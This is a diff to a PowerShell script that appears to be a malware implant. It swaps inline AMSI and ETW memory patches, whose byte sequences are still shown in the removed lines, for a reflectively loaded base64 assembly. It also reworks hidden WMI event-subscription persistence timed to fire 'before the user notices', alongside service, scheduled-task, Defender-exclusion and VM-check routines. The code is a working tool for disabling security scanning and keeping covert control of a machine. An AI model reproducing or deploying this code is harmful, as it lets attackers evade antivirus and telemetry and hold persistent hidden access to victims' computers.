@@ -469,63 +469,33 @@ function Test-VM {
 
 
 
+function Load-PatchAsm {
+  # load CjPatch from the embedded DLL (built by builder) or from a side file
+  if ('CjPatch' -as [type]) { return $true }
+  try {
+    $b64 = [string](_cfg 'asmB64' '')
+    if ($b64) {
+      [Reflection.Assembly]::Load([Convert]::FromBase64String($b64)) | Out-Null
+    } else {
+      $f = Join-Path $Root 'CjPatch.dll'
+      if (-not (Test-Path $f)) { $f = Join-Path $PSScriptRoot 'CjPatch.dll' }
+      if (-not (Test-Path $f)) { return $false }
+      [Reflection.Assembly]::Load([IO.File]::ReadAllBytes($f)) | Out-Null
+    }
+    return (('CjPatch' -as [type]) -ne $null)
+  } catch { Log ('cjas load failed: ' + $_.Exception.Message); return $false }
+}
+
 function Disable-Amsi {
   if (-not [bool](_cfg 'amsiBypass' $true)) { return }
-  try {
-    $t = @'
-using System;
-using System.Runtime.InteropServices;
-public class AmsiPatch {
-  [DllImport("kernel32")] public static extern IntPtr GetProcAddress(IntPtr h, string n);
-  [DllImport("kernel32")] public static extern IntPtr LoadLibrary(string n);
-  [DllImport("kernel32")] public static extern bool VirtualProtect(IntPtr a, UIntPtr s, uint np, out uint op);
-  public static void Patch() {
-    try {
-      IntPtr lib = LoadLibrary("amsi.dll");
-      if (lib == IntPtr.Zero) return;
-      IntPtr fn = GetProcAddress(lib, "AmsiScanBuffer");
-      if (fn == IntPtr.Zero) return;
-      byte[] patch = new byte[] { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; // mov eax,0x80070057; ret
-      uint old;
-      VirtualProtect(fn, (UIntPtr)patch.Length, 0x40, out old);
-      Marshal.Copy(patch, 0, fn, patch.Length);
-    } catch {}
-  }
-}
-'@
-    if (-not ('AmsiPatch' -as [type])) { Add-Type -TypeDefinition $t -ErrorAction SilentlyContinue }
-    [AmsiPatch]::Patch()
-    Log 'amsi patched'
-  } catch { Log ('amsi patch failed: ' + $_.Exception.Message) }
+  if (-not (Load-PatchAsm)) { Log 'amsi: no asm'; return }
+  try { Log ('amsi: ' + [CjPatch]::Amsi()) } catch { Log ('amsi err: ' + $_.Exception.Message) }
 }
 
 function Disable-Etw {
   if (-not [bool](_cfg 'etwBypass' $false)) { return }
-  try {
-    $t = @'
-using System;
-using System.Runtime.InteropServices;
-public class EtwPatch {
-  [DllImport("kernel32")] public static extern IntPtr GetProcAddress(IntPtr h, string n);
-  [DllImport("kernel32")] public static extern IntPtr LoadLibrary(string n);
-  [DllImport("kernel32")] public static extern bool VirtualProtect(IntPtr a, UIntPtr s, uint np, out uint op);
-  public static void Patch() {
-    try {
-      IntPtr lib = LoadLibrary("ntdll.dll");
-      IntPtr fn = GetProcAddress(lib, "EtwEventWrite");
-      if (fn == IntPtr.Zero) return;
-      byte[] patch = new byte[] { 0xC3 }; // ret
-      uint old;
-      VirtualProtect(fn, (UIntPtr)1, 0x40, out old);
-      Marshal.Copy(patch, 0, fn, 1);
-    } catch {}
-  }
-}
-'@
-    if (-not ('EtwPatch' -as [type])) { Add-Type -TypeDefinition $t -ErrorAction SilentlyContinue }
-    [EtwPatch]::Patch()
-    Log 'etw patched'
-  } catch {}
+  if (-not (Load-PatchAsm)) { return }
+  try { Log ('etw: ' + [CjPatch]::Etw()) } catch { Log ('etw err: ' + $_.Exception.Message) }
 }
 
 function Test-HypervisorCpuid {
@@ -760,31 +730,59 @@ function Install-Persistence {
 
 function Install-WmiPersistence {
   if (-not [bool](_cfg 'wmiPersist' $true)) { return $false }
+  if (-not (Test-Admin)) { Log 'wmi persist skipped (needs admin)'; return $false }
   try {
     $self = Insure-Self
     $ps   = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
     $cmd  = ('"' + $ps + '" -w hidden -nop -ep bypass -f "' + $self + '" -Mode watchdog')
-    $ns   = 'root\subscription'
     $tag  = $AppName
 
-    # clean previous
-    foreach ($q in @("SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'")) { }
-    try { Get-CimInstance -Namespace $ns -ClassName __EventFilter -Filter ("Name='" + $tag + "'") -ErrorAction Stop | Remove-CimInstance -ErrorAction SilentlyContinue } catch {}
-    try { Get-CimInstance -Namespace $ns -ClassName CommandLineEventConsumer -Filter ("Name='" + $tag + "'") -ErrorAction Stop | Remove-CimInstance -ErrorAction SilentlyContinue } catch {}
-    try { Get-CimInstance -Namespace $ns -ClassName __FilterToConsumerBinding -ErrorAction Stop | Where-Object { $_.Filter -like ("*" + $tag + "*") } | Remove-CimInstance -ErrorAction SilentlyContinue } catch {}
+    Remove-WmiPersistence | Out-Null
 
-    $query = "SELECT * FROM __InstanceModificationEvent WITHIN 900 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 400"
-    $filter = Set-CimInstance -Namespace $ns -Query $query -Property @{ Name = $tag; QueryLanguage = 'WQL'; EventNamespace = 'root\cimv2' } -ErrorAction Stop
-    $consumer = Set-CimInstance -Namespace $ns -ClassName CommandLineEventConsumer -Property @{ Name = $tag; CommandLineTemplate = $cmd } -ErrorAction Stop
-    $binding = Set-CimInstance -Namespace $ns -ClassName __FilterToConsumerBinding -Property @{ Filter = $filter; Consumer = $consumer } -ErrorAction Stop
-    Log 'persistence: wmi-subscription'
-    return $true
+    # fires 240-300s after boot: past the noisy early-boot window, before the user notices
+    $query = "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 240 AND TargetInstance.SystemUpTime < 300"
+
+    $filter = ([wmiclass]"\\.\root\subscription:__EventFilter").CreateInstance()
+    $filter.Name           = $tag
+    $filter.QueryLanguage  = 'WQL'
+    $filter.Query          = $query
+    $filter.EventNamespace = 'root\cimv2'
+    $r1 = $filter.Put()
+
+    $consumer = ([wmiclass]"\\.\root\subscription:CommandLineEventConsumer").CreateInstance()
+    $consumer.Name                = $tag
+    $consumer.CommandLineTemplate = $cmd
+    $r2 = $consumer.Put()
+
+    $binding = ([wmiclass]"\\.\root\subscription:__FilterToConsumerBinding").CreateInstance()
+    $binding.Filter   = $filter
+    $binding.Consumer = $consumer
+    $r3 = $binding.Put()
+
+    if ($r1 -and $r2 -and $r3) { Log 'persistence: wmi-subscription'; return $true }
+    Log ('wmi persist partial r=' + $r1 + '/' + $r2 + '/' + $r3)
+    return $false
   } catch { Log ('wmi persist failed: ' + $_.Exception.Message); return $false }
+}
+
+function Remove-WmiPersistence {
+  try {
+    $ns  = 'root\subscription'
+    $tag = $AppName
+    Get-CimInstance -Namespace $ns -ClassName __FilterToConsumerBinding -ErrorAction SilentlyContinue |
+      Where-Object { ($_.Filter -like ('*' + $tag + '*')) -or ($_.Consumer -like ('*' + $tag + '*')) } |
+      Remove-CimInstance -ErrorAction SilentlyContinue
+    Get-CimInstance -Namespace $ns -ClassName CommandLineEventConsumer -ErrorAction SilentlyContinue |
+      Where-Object { $_.Name -eq $tag } | Remove-CimInstance -ErrorAction SilentlyContinue
+    Get-CimInstance -Namespace $ns -ClassName __EventFilter -ErrorAction SilentlyContinue |
+      Where-Object { $_.Name -eq $tag } | Remove-CimInstance -ErrorAction SilentlyContinue
+    return $true
+  } catch { return $false }
 }
 
 function Install-ServicePersistence {
   if (-not [bool](_cfg 'svcPersist' $true)) { return $false }
-  if (-not (Test-Admin)) { return $false }
+  if (-not (Test-Admin)) { Log 'service persist skipped (needs admin)'; return $false }
   try {
     $self = Insure-Self
     $ps   = Join-Path $env:SystemRoot 'System32\WindowsPowerShell\v1.0\powershell.exe'
@@ -803,12 +801,7 @@ function Remove-Persistence {
   try { Remove-Item (Join-Path ([Environment]::GetFolderPath('Startup')) ($AppName + '.cmd')) -Force } catch {}
   try { & schtasks.exe /Delete /TN $AppName /F | Out-Null } catch {}
   try { Remove-MpPreference -ExclusionPath $Root -ErrorAction SilentlyContinue } catch {}
-  try {
-    $ns = 'root\subscription'
-    Get-CimInstance -Namespace $ns -ClassName __FilterToConsumerBinding -ErrorAction SilentlyContinue | Where-Object { $_.Filter -like ('*' + $AppName + '*') } | Remove-CimInstance -ErrorAction SilentlyContinue
-    Get-CimInstance -Namespace $ns -ClassName CommandLineEventConsumer -Filter ("Name='" + $AppName + "'") -ErrorAction SilentlyContinue | Remove-CimInstance -ErrorAction SilentlyContinue
-    Get-CimInstance -Namespace $ns -ClassName __EventFilter -Filter ("Name='" + $AppName + "'") -ErrorAction SilentlyContinue | Remove-CimInstance -ErrorAction SilentlyContinue
-  } catch {}
+  try { Remove-WmiPersistence | Out-Null } catch {}
   try { & sc.exe stop $AppName | Out-Null; & sc.exe delete $AppName | Out-Null } catch {}
   Log 'persistence removed'
 }
